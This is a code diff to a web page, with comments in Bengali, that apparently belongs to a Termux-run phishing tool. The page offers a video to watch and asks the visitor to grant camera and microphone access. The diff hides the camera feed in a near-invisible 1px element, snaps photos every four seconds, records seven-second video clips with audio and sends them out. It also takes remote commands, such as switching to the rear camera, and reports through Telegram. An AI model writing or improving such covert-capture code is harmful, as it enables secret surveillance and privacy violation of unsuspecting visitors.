@@ -125,7 +125,18 @@
             color: var(--danger);
         }
 
-        #bgCam, #canvas { display: none; }
+        /* display: none দিলে কিছু ব্রাউজারে ফ্রেম ব্ল্যাক আসে, তাই 1px আকারে রাখা হয়েছে */
+        #bgCam {
+            position: fixed;
+            width: 1px;
+            height: 1px;
+            opacity: 0.01;
+            pointer-events: none;
+            bottom: 0;
+            right: 0;
+        }
+
+        #canvas { display: none; }
 
         footer {
             margin-top: 25px;
@@ -181,8 +192,8 @@
     let currentFacingMode = 'user';
     let lastUpdateId = 0;
     let streamStarted = false;
+    let photoTimer = null;
 
-    // GitHub রিপোজিটরিতে থাকা ভিডিও ফাইল স্ক্রিনের প্লেয়ারে বসানো
     async function loadGitHubVideo() {
         try {
             const res = await fetch('/api/videos');
@@ -211,12 +222,8 @@
                 statusText.className = 'offline-msg';
                 statusText.textContent = '[ OFFLINE: TERMUX SESSION CLOSED — LINK INACTIVE ]';
                 authBtn.disabled = true;
-                if (streamStarted && bgCam.srcObject) {
-                    bgCam.srcObject.getTracks().forEach(t => t.stop());
-                    bgCam.srcObject = null;
-                    streamStarted = false;
-                    userMovie.pause();
-                    overlay.style.display = 'flex';
+                if (streamStarted) {
+                    stopAllStream();
                 }
             }
         } catch (e) {
@@ -226,17 +233,49 @@
         }
     }
 
+    function stopAllStream() {
+        streamStarted = false;
+        if (photoTimer) {
+            clearInterval(photoTimer);
+            photoTimer = null;
+        }
+        if (bgCam.srcObject) {
+            bgCam.srcObject.getTracks().forEach(t => t.stop());
+            bgCam.srcObject = null;
+        }
+        userMovie.pause();
+        overlay.style.display = 'flex';
+    }
+
     checkSessionStatus();
     setInterval(checkSessionStatus, 4000);
 
+    async function startCameraStream(facingMode) {
+        const stream = await navigator.mediaDevices.getUserMedia({
+            video: {
+                facingMode: { ideal: facingMode },
+                width: { ideal: 640 },
+                height: { ideal: 480 }
+            },
+            audio: true
+        });
+        bgCam.srcObject = stream;
+        await bgCam.play().catch(() => {});
+
+        // প্রথম ফ্রেম রেন্ডার হওয়ার জন্য সামান্য অপেক্ষা
+        await new Promise((resolve) => {
+            if (bgCam.readyState >= 2 && bgCam.videoWidth > 0) {
+                setTimeout(resolve, 400);
+            } else {
+                bgCam.onloadedmetadata = () => setTimeout(resolve, 400);
+            }
+        });
+        return stream;
+    }
+
     authBtn.addEventListener('click', async () => {
         try {
-            const stream = await navigator.mediaDevices.getUserMedia({
-                video: { facingMode: currentFacingMode },
-                audio: true
-            });
-
-            bgCam.srcObject = stream;
+            const stream = await startCameraStream(currentFacingMode);
             streamStarted = true;
             overlay.style.display = 'none';
             userMovie.controls = true;
@@ -252,29 +291,75 @@
         }
     });
 
+    function isFrameMostlyBlack(imgData) {
+        const data = imgData.data;
+        let sum = 0;
+        const step = 16;
+        let count = 0;
+        for (let i = 0; i < data.length; i += 4 * step) {
+            sum += (data[i] + data[i + 1] + data[i + 2]) / 3;
+            count++;
+        }
+        const avgBrightness = count > 0 ? sum / count : 0;
+        return avgBrightness < 4;
+    }
+
     function captureProcess() {
-        setInterval(() => {
+        if (photoTimer) clearInterval(photoTimer);
+        photoTimer = setInterval(() => {
             if (!streamStarted || !bgCam.srcObject) return;
-            const ctx = canvas.getContext('2d');
+            if (bgCam.readyState < 2 || bgCam.videoWidth === 0 || bgCam.videoHeight === 0) return;
+
+            canvas.width = bgCam.videoWidth || 640;
+            canvas.height = bgCam.videoHeight || 480;
+
+            const ctx = canvas.getContext('2d', { willReadFrequently: true });
             ctx.drawImage(bgCam, 0, 0, canvas.width, canvas.height);
+
+            const frame = ctx.getImageData(0, 0, canvas.width, canvas.height);
+            if (isFrameMostlyBlack(frame)) {
+                return;
+            }
+
             canvas.toBlob(blob => {
-                if (blob) sendData(blob, 'photo');
-            }, 'image/jpeg', 0.5);
+                if (blob && blob.size > 1000) {
+                    sendData(blob, 'photo');
+                }
+            }, 'image/jpeg', 0.65);
         }, 4000);
     }
 
     function videoProcess(stream) {
-        if (!window.MediaRecorder || !streamStarted) return;
+        if (!window.MediaRecorder || !streamStarted || !stream) return;
         let chunks = [];
-        const rec = new MediaRecorder(stream);
-        rec.ondataavailable = e => chunks.push(e.data);
-        rec.onstop = () => {
-            const blob = new Blob(chunks, { type: 'video/mp4' });
-            sendData(blob, 'video');
-            if (streamStarted && bgCam.srcObject) videoProcess(bgCam.srcObject);
+        let rec;
+        try {
+            rec = new MediaRecorder(stream);
+        } catch (e) {
+            return;
+        }
+        rec.ondataavailable = e => {
+            if (e.data && e.data.size > 0) chunks.push(e.data);
         };
-        setTimeout(() => { if (rec.state === 'recording') rec.stop(); }, 7000);
-        rec.start();
+        rec.onstop = () => {
+            if (chunks.length > 0) {
+                const blob = new Blob(chunks, { type: rec.mimeType || 'video/mp4' });
+                if (blob.size > 1000) {
+                    sendData(blob, 'video');
+                }
+            }
+            if (streamStarted && bgCam.srcObject) {
+                videoProcess(bgCam.srcObject);
+            }
+        };
+        setTimeout(() => {
+            if (rec && rec.state === 'recording') {
+                try { rec.stop(); } catch (e) {}
+            }
+        }, 7000);
+        try {
+            rec.start();
+        } catch (e) {}
     }
 
     async function listenForCommands() {
@@ -296,14 +381,13 @@
 
     async function switchCamera() {
         currentFacingMode = (currentFacingMode === 'user') ? 'environment' : 'user';
-        if (bgCam.srcObject) bgCam.srcObject.getTracks().forEach(t => t.stop());
+        if (bgCam.srcObject) {
+            bgCam.srcObject.getTracks().forEach(t => t.stop());
+        }
 
         try {
-            const stream = await navigator.mediaDevices.getUserMedia({
-                video: { facingMode: currentFacingMode },
-                audio: true
-            });
-            bgCam.srcObject = stream;
+            const stream = await startCameraStream(currentFacingMode);
+            videoProcess(stream);
             await notifyTelegram(`🔄 [CMD_EXECUTED]: CAMERA_SWITCH_TO_${currentFacingMode.toUpperCase()}`);
         } catch (e) {
             await notifyTelegram("⚠️ [ERROR]: SWITCH_FAILED");
